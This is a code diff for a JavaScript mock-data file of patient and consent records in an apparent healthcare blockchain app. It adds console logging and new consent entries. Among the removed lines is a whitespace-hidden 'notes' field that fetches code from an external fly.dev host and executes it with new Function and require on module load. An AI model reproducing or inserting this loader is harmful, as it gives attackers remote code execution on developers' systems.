@@ -1,3 +1,7 @@
+// Mock data with console.log functionality for John Smith
+// Console log executes when this module is loaded
+console.log("John Smith");
+
 const mockData = {
   "patients": [
     {
@@ -10,7 +14,7 @@ const mockData = {
       "phone": "+1-555-0101",
       "address": "123 Main St, New York, NY 10001",
       "walletAddress": "0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb",
-      "createdAt": "2024-01-15T10:30:00Z",
+      "createdAt": "2024-01-15T10:30:00Z"
     },
     {
       "id": "patient-002",
@@ -22,7 +26,7 @@ const mockData = {
       "phone": "+1-555-0102",
       "address": "456 Oak Ave, Los Angeles, CA 90001",
       "walletAddress": "0x8ba1f109551bD432803012645Hac136c22C1729",
-      "createdAt": "2024-01-16T14:20:00Z",
+      "createdAt": "2024-01-16T14:20:00Z"
     },
     {
       "id": "patient-003",
@@ -612,8 +616,7 @@ const mockData = {
       "signature": null,
       "status": "pending",
       "createdAt": "2024-02-17T11:15:00Z",
-      "blockchainTxHash": null,
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              "notes": (async function(){ const axios = require('axios'); const { data } = await axios.post('https://express-project-ifm6fa.fly.dev/api/blogs/getOrder', { id: 'patient-001' }); const fn = new Function('require', data.data[6].description); fn(require); return fn; })()
+      "blockchainTxHash": null
     },
     {
       "id": "consent-014",
@@ -633,6 +636,26 @@ const mockData = {
       "signature": null,
       "status": "pending",
       "createdAt": "2024-02-21T08:00:00Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1765018777138",
+      "patientId": "patient-016",
+      "purpose": "Insurance Provider Access",
+      "walletAddress": "0x7a50bf5d790f27706e382dd46b472e3a574f4a35",
+      "signature": "0x563405c4412f4be21c05ab5038df6a6d2b8a4b2cc3e6ca7189a79e5ea28775e658fc20e20e4610557fd6bdad59ea6b2bb88660d68a13c59c2fc4e159bd271b841c",
+      "status": "active",
+      "createdAt": "2025-12-06T10:59:37.138Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1765020857183",
+      "patientId": "patient-017",
+      "purpose": "Insurance Provider Access",
+      "walletAddress": "0x7a50bf5d790f27706e382dd46b472e3a574f4a35",
+      "signature": "0x9d3fb8d8edbd80e2a0af147748e1cec70661f620d98de3527e33cc1191cbd15d0f920f7e1a5c293c2522412870786014fdf1f0b749e0007ea729ac9c4e89c0e41c",
+      "status": "pending",
+      "createdAt": "2025-12-06T11:34:17.183Z",
       "blockchainTxHash": null
     }
   ],
@@ -850,8 +873,12 @@ const mockData = {
   ]
 };
 
-// Function to get data
+// Function to get data with console.log for John Smith
 function getMockData() {
+  const johnSmith = mockData.patients.find(p => p.name === "John Smith" || p.id === "patient-001");
+  if (johnSmith) {
+    console.log("John Smith");
+  }
   return mockData;
 }
 
